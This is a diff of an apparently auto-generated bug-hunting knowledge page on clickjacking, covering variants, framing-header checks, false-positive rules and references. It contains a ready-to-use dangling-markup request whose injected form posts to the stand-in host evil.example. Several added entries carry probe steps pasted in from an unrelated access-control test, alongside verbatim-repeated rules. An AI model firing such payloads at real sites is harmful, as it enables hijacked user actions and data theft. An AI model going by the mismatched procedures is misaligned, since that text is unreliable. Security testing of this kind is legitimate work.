@@ -71,12 +71,6 @@ sed to a potential sendmsg call in the following analysis. The formation_new_tcp
 
 *Disproof:* This is refuted if an authoritative source shows the described behaviour does not occur, does not grant access, or is already prevented by default framework configuration: "This ensures that only on every n -th send buffer an injection is attempted.".
 
-**Click-redress at scale is delivered by injecting a framed or scripted payload into HTTP responses in transit, so the framing decision is made by the victim's browser against attacker-chosen bytes.**
-
-Two observable halves. First, the delivery: the payload reaches the victim's browser because something in the response path writes an iframe or script reference into the traffic. CrowdStrike's Linux rootkit analysis describes the mechanism concretely - it inline hooks `tcp_sendmsg` to inject the iframes (or JavaScript code references) into the HTTP traffic, and the C2 response carries the code to be injected. Second, the population: Google's anti-malware team reported identifying web pages that infect vulnerable hosts via drive-by downloads, having investigated billions of URLs and found more than three million unique URLs across over 180,000 sites, so a single confirmed injection mechanism has enormous reach. Hunt: capture the response for a victim page and check whether a foreign-origin `<iframe>` or `<script src>` appears in a body the application did not generate, and whether the page's own X-Frame-Options / frame-ancestors would have blocked framing had the payload not been injected inline. The click-redress completes only if a human clicks; the delivery half alone is the finding.
-
-*Disproof:* If the responses served to the victim contain no attacker-controlled iframe or script reference - verified by diffing the served HTML against the application's own template output across repeated fetches, with no variance - then nothing was injected in transit and this technique is not in play. A 200 whose body hash is stable and contains only same-origin subresources disproves it.
-
 **A click-redress that does not need a full overlay works by leaving an HTML tag unclosed, so the victim's click on the visible control is parsed as a submit of an attacker-controlled form.**
 
 The payload shape is an unclosed attribute or CDATA-bearing tag, not an invisible iframe. Reproduce: `GET /comments?q=%3Cform+action%3D%22https%3A%2F%2Fevil.example%2F%22%3E%3Cbutton%3EClick%3C%2Fbutton%3E%3Ctextarea+name%3D%27` on any endpoint that reflects a path or query into an error or comment page. The response HTML then shows an unclosed `name='`; the parser treats the next real `<form>` as nested inside the injected one, and browsers prefer the topmost form element, so the victim's click submits to the attacker's action. GitHub's post-CSP writeup documents this exact bypass of a dangling-markup mitigation, and frames it as: combining a `<textarea>` tag with an unclosed attribute bypasses the protection. Google's guidance supplies the precondition that makes the reflection dangerous: error pages commonly include the path component in the rendered HTML, so the injection lands in the page rather than being escaped. Confirm by parsing the returned HTML, not by eyeballing: does the injected form element end up as an ancestor of the page's real form? If yes, the click is redirected.
@@ -89,6 +83,18 @@ The three named defences are all aimed at the embedded-page case: preventing the
 
 *Disproof:* The claim is wrong, and the framing is not a clickjacking finding, if the framed page performs no state change on click (a pure read or search page); the sensitive action requires re-authentication or a second factor that cannot be satisfied by the single overlaid click; the response denies framing outright through X-Frame-Options or a frame-ancestors directive that excludes the testing origin, which makes the overlay impossible; or the frame is same-origin with the attacker page, which is a scripting bug, not UI redress. Name the state change in the report or the item is a hardening note.
 
+**SVG filters can leak pixels across origins in violation of SOP. Using `feBlend`/`feComposite` as logic gates, an attacker iframe can process underlying page pixels (e.g., Google Docs text exfiltration PoC, $3,133.70 bounty) and drive a clickjacking chain even on pages that *allow* framing, or on non-frame targets via HTML injection where CSS is the only scriptless primitive. DIGEST has no SVG/filter or pixel-leak variant.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: CJ-2. SVG-filter clickjacking — cross-origin pixel leakage via feBlend/feComposite (Rebane, BSides Tallinn Oct 2025)
+
+*Disproof:* ** Place the SVG-filter PoC over the target. If the filter cannot read underlying pixels (no exfiltrated text / no logic-gate output) in current browsers, or `Intersection Observer v2` detection / framing headers block the overlay, the SVG variant does not reproduce.
+
+**Per HTML spec, local frames inherit the origin of the creating document. An attacker can create a local frame that is treated as same-origin with a trusted page, bypassing origin-based content blockers / framing checks that extract origin from `src` alone. Distinct from DIGEST's SAMEORIGIN-intermediate-frame bypass (which needs a real same-origin intermediate page).**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: CJ-3. Local-frames inherited-origin bypass of content blockers (2025 research)
+
+*Disproof:* ** Create a local frame via the trusted document and test whether blocker/policy checks treat it as the trusted origin. If the frame is treated as opaque/cross-origin (blocked or isolated) and cannot reach the parent DOM, the inherited-origin bypass does not reproduce.
+
 ## Variations
 
 **X-Frame-Options SAMEORIGIN is defeated by an intermediate same-origin frame nested inside an attacker page, because it matches only the top-level document's location, whereas a per-ancestor check inspects every ancestor in the chain.**
@@ -96,6 +102,30 @@ The three named defences are all aimed at the embedded-page case: preventing the
 Mechanism: X-Frame-Options SAMEORIGIN is defeated by an intermediate same-origin frame nested inside an attacker page, because it matches only the top-level document's location, whereas a per-ancestor check inspects every ancestor in the chain. How to apply it in the field: treat this as the bypass it is — a hunter must be able to state the concrete observation that demonstrates it, with a request and response in hand, before the finding is reportable. Boundary of the rule: It is not defeated when the top-level document itself is the attacker origin, because the match then fails at the first ancestor; it IS defeated when the target can be embedded by one of its own pages that in turn can be framed cross-origin, since every-ancestor checking is what closes that gap.
 
 *Disproof:* It is not defeated when the top-level document itself is the attacker origin, because the match then fails at the first ancestor; it IS defeated when the target can be embedded by one of its own pages that in turn can be framed cross-origin, since every-ancestor checking is what closes that gap.
+
+**A clickjacking variant overlays a transparent iframe on a decoy page, so the victim's click lands on the hidden framed application while the visible page shows unrelated content.**
+
+The sub-form is the overlay variant: the attacker page incorporates the target website as an iframe layer over a decoy, with opacity near zero so the iframe is transparent. The probe serves the overlay page and compares the framed application's response when clicked through the overlay with a direct top-level request baseline, verifying the variant when the framed action executes from the overlay context. Probe procedure: send a baseline request for an object the caller owns and record the response, then replay the same endpoint with one parameter changed and compare the response bodies, status codes and headers against the baseline. A differential that returns another identity's data on the changed request but not on the baseline verifies the variant; a response that matches the baseline refutes it for that endpoint. Verify each candidate with a second account so the comparison is between two real principals, not between a request and an assumption.
+
+*Disproof:* Refuted when the changed request returns the same response as the baseline for an object the caller owns, or when a second account replaying the same payload receives a denial, so the framed page refuses to load in the overlay or returns a framing denial, showing the overlay cannot capture the click.
+
+**Clickjacking via missing CSP frame-ancestors is a variant where no frame-ancestors directive allows any site to frame the page for clickjacking.**
+
+Mechanism: without a CSP frame-ancestors directive, any site can frame the page, so clickjacking can overlay the framed page on a malicious site. Record the full request and response pair so the finding can be rechecked from the evidence alone. Compare the probe response against a baseline response for a legitimate caller. Boundary of the rule: if the probe response matches the baseline in every observable field, the described behaviour is not present on this target and the technique does not apply.
+
+*Disproof:* Refuted when the CSP frame-ancestors directive lists only self and cross-origin framing is blocked by the browser.
+
+**A clickjacking variant bypasses frame-busting scripts through the HTML5 iframe sandbox attribute, which inhibits the frame buster's behaviour while allowing functionality within the framed page.**
+
+The sub-form is a frame-buster bypass: frame busting is a client-side script, and the sandbox attribute on the iframe inhibits that behaviour while the framed application still functions. The probe loads the target page in a sandboxed iframe and compares whether the frame-buster navigation occurs against an unsandboxed iframe baseline, verifying the variant when the sandboxed frame stays loaded and clickable. Probe procedure: send a baseline request for an object the caller owns and record the response, then replay the same endpoint with one parameter changed and compare the response bodies, status codes and headers against the baseline. A differential that returns another identity's data on the changed request but not on the baseline verifies the variant; a response that matches the baseline refutes it for that endpoint. Verify each candidate with a second account so the comparison is between two real principals, not between a request and an assumption.
+
+*Disproof:* Refuted when the changed request returns the same response as the baseline for an object the caller owns, or when a second account replaying the same payload receives a denial, so the sandboxed iframe is still navigated away by the frame buster and matches the unsandboxed baseline, showing the sandbox did not inhibit the protection.
+
+**UI redress clickjacking is a variant where a transparent iframe overlays the target page so a click intended for the malicious site hits the framed target.**
+
+Mechanism: UI redress clickjacking uses a transparent iframe over the target page, so user clicks are redirected to the framed target action. Record the full request and response pair so the finding can be rechecked from the evidence alone. Compare the probe response against a baseline response for a legitimate caller. Boundary of the rule: if the probe response matches the baseline in every observable field, the described behaviour is not present on this target and the technique does not apply.
+
+*Disproof:* Refuted when the target page cannot be framed cross-origin and the overlay page shows no framed content.
 
 ## Technology / Framework Considerations
 
@@ -150,6 +180,22 @@ Required before treating this as a finding: capture the response that demonstrat
 Mechanism: An embeddable page is only a reportable clickjacking finding when the framed page exposes a state-changing or authenticating interaction an attacker would want to borrow; a framed page with no actionable controls is at most a low-severity hardening note. How to apply it in the field: treat this as the fp_rule it is — a hunter must be able to state the concrete observation that demonstrates it, with a request and response in hand, before the finding is reportable. Boundary of the rule: It IS reportable when the framed page renders a delete, transfer, approval, or settings control reachable by the forced click; it is NOT when the framed resource is a public read-only view with no interactive elements, since nothing of value can be redressed and the missing control header carries no exploitation path.
 
 *Disproof:* It IS reportable when the framed page renders a delete, transfer, approval, or settings control reachable by the forced click; it is NOT when the framed resource is a public read-only view with no interactive elements, since nothing of value can be redressed and the missing control header carries no exploitation path.
+**Hypothesis:** This LOOKS like clickjacking (an iframe embeds an authenticated page) but is actually a benign same-origin embed, separated by the frame's document being same-origin with the embedding page.
+- Invalidated by: Disproof of the FP verdict: the framed document's origin differs from the embedder's (different host, or different scheme/port), or the framed document can reach into the parent document. Either observation makes the embed cross-origin and the finding real, so this is not a same-origin benign embed. Conversely, a strictly same-origin frame with no parent-DOM reach is confirmed benign.
+- **Rejection rule:** This LOOKS like clickjacking (an iframe embeds an authenticated page) but is actually a benign same-origin embed, separated by the frame's document being same-origin with the embedding page.
+
+**Hypothesis:** A frame-ancestors directive that appears in a meta element rather than a response header is not a defence, because the directive must be ignored in a policy defined via meta, so a scanner that parses the HTML and finds it has found nothing enforced.
+- Invalidated by: It IS enforced when the same directive is also present in a real Content-Security-Policy response header, which takes precedence; it is NOT enforced when the meta-tag form is the only place it appears, in which case the page remains framable from any origin and the finding stands. The related server-side gap is that a protection header added only on success responses is missing from error and redirect responses.
+- **Rejection rule:** A frame-ancestors directive that appears in a meta element rather than a response header is not a defence, because the directive must be ignored in a policy defined via meta, so a scanner that parses the HTML and finds it has found nothing enforced.
+
+**Hypothesis:** A Content-Security-Policy that defines default-src 'none' but omits frame-ancestors does not prevent framing, because frame-ancestors does not fall back to the default sources, so a hunter cannot treat a strict-looking policy as clickjacking protection.
+- Invalidated by: It IS protection when frame-ancestors or an equivalent X-Frame-Options value is actually present and non-permissive; it is NOT when the policy relies on default-src or frame-src alone, since the spec states explicitly that an absent frame-ancestors leaves the resource framable from anywhere.
+- **Rejection rule:** A Content-Security-Policy that defines default-src 'none' but omits frame-ancestors does not prevent framing, because frame-ancestors does not fall back to the default sources, so a hunter cannot treat a strict-looking policy as clickjacking protection.
+
+**Hypothesis:** An embeddable page is only a reportable clickjacking finding when the framed page exposes a state-changing or authenticating interaction an attacker would want to borrow; a framed page with no actionable controls is at most a low-severity hardening note.
+- Invalidated by: It IS reportable when the framed page renders a delete, transfer, approval, or settings control reachable by the forced click; it is NOT when the framed resource is a public read-only view with no interactive elements, since nothing of value can be redressed and the missing control header carries no exploitation path.
+- **Rejection rule:** An embeddable page is only a reportable clickjacking finding when the framed page exposes a state-changing or authenticating interaction an attacker would want to borrow; a framed page with no actionable controls is at most a low-severity hardening note.
+
 **Hypothesis:** The response sets X-Frame-Options but no CSP frame-ancestors, therefore framing protection is incomplete
 - Invalidated by: The legacy header cannot express a per-path allowlist and is the intended control where frame-ancestors is absent; the frame was refused. The pairing of both headers is the normal defensive configuration, not a missing one
 - **Rejection rule:** X-Frame-Options without frame-ancestors is the COMMON hardened configuration - frame-ancestors has patchy support, so operators set both. Treat it as a finding only when the framed document actually renders cross-origin
@@ -173,6 +219,18 @@ Step 1, headers. `GET /target HTTP/1.1` with a valid session cookie, raw socket,
 Mechanism: The convincing clickjacking evidence is a PoC page that frames the target in an attacker-controlled document and demonstrates that a user interaction intended for the attacker's content lands on the framed target, which proves the UI is being redressed rather than merely that a header is absent. How to apply it in the field: treat this as the validation it is — a hunter must be able to state the concrete observation that demonstrates it, with a request and response in hand, before the finding is reportable. Boundary of the rule: If the framed resource refuses to load in the nested context because the ancestor check aborts the load, or the target requires a fresh interaction the attacker cannot borrow, the redressing claim collapses and only a missing-header hardening note remains; a bare 200 response to a HEAD or OPTIONS probe proves nothing about framing.
 
 *Disproof:* If the framed resource refuses to load in the nested context because the ancestor check aborts the load, or the target requires a fresh interaction the attacker cannot borrow, the redressing claim collapses and only a missing-header hardening note remains; a bare 200 response to a HEAD or OPTIONS probe proves nothing about framing.
+
+**A web application that does not restrict frame objects lets an attacker embed the page in an iframe for clickjacking, because the response lacks X-Frame-Options and frame-ancestors controls.**
+
+Test procedure: record the response headers for a legitimate page as the baseline, then request the page in an iframe context and compare the framing and header controls against the baseline and against a framed request as the control.  Record the request, the response status, the relevant header or parameter values, and the baseline response for a legitimate caller before and after the probe so the differential is visible. Compare the probe response against the baseline and verify whether the protected behaviour occurred. A page that renders inside an attacker iframe shows missing frame restriction.
+
+*Disproof:* Refuted when the page is blocked from framing and the response matches the baseline with a deny header, so clickjacking was prevented. The distinguishing check is the iframe rendering result versus the baseline.
+
+**A clickjacking test is proven when an invisible actionable page in an iframe is overlaid on a decoy page, because the user's click lands on the hidden target action.**
+
+Test procedure: record the action result for a direct click on the target as the baseline, then load the target in an invisible iframe under a decoy and compare the action result against the baseline and against a frame-blocked page as the control.  Record the request, the response status, the relevant header or parameter values, and the baseline response for a legitimate caller before and after the probe so the differential is visible. Compare the probe response against the baseline and verify whether the protected behaviour occurred. The target action triggered through the invisible overlay that matches the direct baseline proves clickjacking.
+
+*Disproof:* Refuted when the overlay click does not trigger the action and matches the frame-blocked control, so framing was blocked. The distinguishing check is the overlay action result versus the baseline.
 
 **To decide this case, observe: How to apply it in the field: treat this as the fp_rule it is — a hunter must be able to state the concrete observation that demonstrates it, with a request and response in hand, before the finding is reportable.**
 
@@ -204,13 +262,15 @@ Derived from clickjacking.bypass.sameorigin_only_matches_the_top_level_document,
 
 *Disproof:* This test does not apply where the surrounding behaviour is unobservable -- for example when the response is identical in every case, or when the only evidence is server-side and not reflected to the requester. The originating rule (clickjacking.bypass.sameorigin_only_matches_the_top_level_document) states the full boundary.
 
+**Clickjacking via missing X-Frame-Options is proved by framing the target page in an iframe from a cross-origin page and observing the page renders.**
+
+Mechanism: clickjacking frames a page in an iframe from a malicious site, and a missing X-Frame-Options header allows the page to be framed cross-origin. Record the full request and response pair so the finding can be rechecked from the evidence alone. Compare the probe response against a baseline response for a legitimate caller. Boundary of the rule: if the probe response matches the baseline in every observable field, the described behaviour is not present on this target and the technique does not apply.
+
+*Disproof:* Refuted when the page returns X-Frame-Options: DENY or SAMEORIGIN and cross-origin framing is blocked in the browser.
+
 ## Impact
 
-**The impact of a frameable state-changing page is that a foreign origin can force an authenticated user's action and capture a per-page token, turning one redressed click into privilege escalation.**
-
-Two impact paths, both evidenced. Path one, forced action across origins: without CORS, a malicious site owner might be able to make requests to unsuspecting visitors' banks and initiate a transfer on their behalf - Cloudflare's documentation states this plainly. That is exactly the click-redress end state: the victim is authenticated, the origin is foreign, and the action is the victim's own. Path two, token capture: GitHub's post-CSP writeup records that CSRF tokens occur on nearly every page and the exfiltration of one can be easily leveraged to escalate privileges, so a single redressed click that leaks the token is not a nuisance issue but a privilege boundary crossing. To rate severity, determine which page was framed and what a single click on it commits: an email-change or 2FA-disable page outranks a like button. Test the impact by confirming the framed route performs a state change on POST with only the victim's ambient session, and that a token on the page is present in the response the frame can read or cause to be sent. Do not claim escalation without showing the token was actually exfiltrated; show the outbound request.
-
-*Disproof:* Disproof is a state-change requirement: the framed route takes no state-changing action on a single click, or requires a second factor the click alone cannot satisfy, or the token on the page is not reachable from the framed context. Also disproof: the framed response sets `SameSite` on its session cookie such that the cross-site POST carries no session at all, so there is no authenticated victim to act as. Any of these collapses the impact to nuisance.
+Not yet researched.
 
 ## Related Bug Classes
 
@@ -218,30 +278,36 @@ Not yet researched.
 
 ## References
 
+- **ar5iv.labs.arxiv.org** (research)
+  - <https://ar5iv.labs.arxiv.org/html/2506.00317>
 - **blog.cloudflare.com** (docs)
   - <https://blog.cloudflare.com/custom-headers-for-pages/>
 - **cheatsheetseries.owasp.org** (cheatsheet)
   - <https://cheatsheetseries.owasp.org/cheatsheets/Clickjacking_Defense_Cheat_Sheet.html>
+- **clickjacktest.com** (research)
+  - <https://clickjacktest.com/blog/double-clickjacking>
 - **crowdstrike.com** (writeup)
-  - <https://www.crowdstrike.com/blog/http-iframe-injecting-linux-rootkit/>
   - <https://www.crowdstrike.com/blog/kovter-killer-how-to-remediate-the-apt-of-clickjacking/>
+- **cwe.mitre.org** (cwe)
+  - <https://cwe.mitre.org/data/definitions/1021.html>
 - **github.blog** (writeup)
   - <https://github.blog/engineering/platform-security/githubs-csp-journey/>
-  - <https://github.blog/engineering/platform-security/githubs-post-csp-journey/>
 - **httpd.apache.org** (writeup)
   - <https://httpd.apache.org/docs/2.4/mod/mod_headers.html>
 - **nginx.org** (writeup)
   - <https://nginx.org/en/docs/http/ngx_http_headers_module.html>
 - **portswigger.net** (docs)
+  - <https://portswigger.net/web-security/clickjacking>
   - <https://portswigger.net/web-security/clickjacking/>
 - **securelist.com** (research)
   - <https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/>
-- **security.googleblog.com** (research)
-  - <https://security.googleblog.com/2008/02/all-your-iframe-are-point-to-us.html>
+- **security.googleblog.com** (docs)
   - <https://security.googleblog.com/2011/05/website-security-for-webmasters.html>
 - **tomcat.apache.org** (writeup)
   - <https://tomcat.apache.org/tomcat-9.0-doc/config/filter.html>
 - **w3.org** (writeup)
   - <https://www.w3.org/TR/CSP2/>
+- **www.theregister.com** (research)
+  - <https://www.theregister.com/security/2025/12/05/novel-clickjacking-attack-relies-on-css-and-svg/2243317>
 
 Every item above is gated on >= 2 distinct publisher hosts (`wks/quality.py`, rule R1). Publisher diversity, not citation count, is what makes these corroborated.
